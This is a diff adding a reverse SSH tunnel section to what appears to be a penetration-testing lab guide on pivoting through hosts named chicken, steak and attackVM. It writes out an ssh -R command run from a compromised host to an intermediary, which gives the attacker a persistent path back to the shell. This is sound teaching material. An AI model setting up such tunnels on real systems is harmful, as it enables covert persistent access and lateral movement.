@@ -89,3 +89,33 @@ attackVM $ curl --socks5 127.0.0.1:44444 http://steak.test.ssh/steak.php
 </body>
 </html>
 ```
+
+The key part here is that only the **last hop** is dynamic (`-D`).  All other listeners should be static (`-L`).
+
+# Reverse SSH Tunnel
+
+Hosts involved:
+
+* chicken (192.168.1.244)
+* steak (192.168.1.184)
+* attackVM (192.168.1.134)
+
+In this scenario, let's assert we've got a shell on `steak` but we cannot connect directly from our `attackVM`.  Instead, we'll set up a tunnel from `steak` to `chicken`; then establish a new connection from `attackVM` to `chicken` and connect locally on `chicken` into the tunnel to reach our shell on `steak`.
+
+First set up the tunnel from `steak` to `chicken`.  In this case, we have created an SSH key pair on `steak` and added the public key to `~chicken/.ssh/authorized_keys` on `chicken`.
+
+```
+filet@steak:~$ ssh -o StrictHostKeyChecking=no -o TCPKeepAlive=yes -p 22 -N -f -R 6666:127.0.0.1:5555 tuna@chicken.test.ssh
+```
+
+Note that SSH is listening on port **5555** on `steak`, and the default **22** on `chicken`.  Next we'll connect to `chicken` from `attackVM` then complete the connection to `steak` via the exposed listener.
+
+```
+attackVM $ ssh tuna@chicken.test.ssh
+tuna@chicken:~$ ssh -p 6666 filet@localhost
+filet@localhost's password: 
+filet@steak:~$ hostname --fqdn
+steak.test.ssh
+```
+
+Now we have access to our shell on `steak` using `chicken` as an intermediary hop.
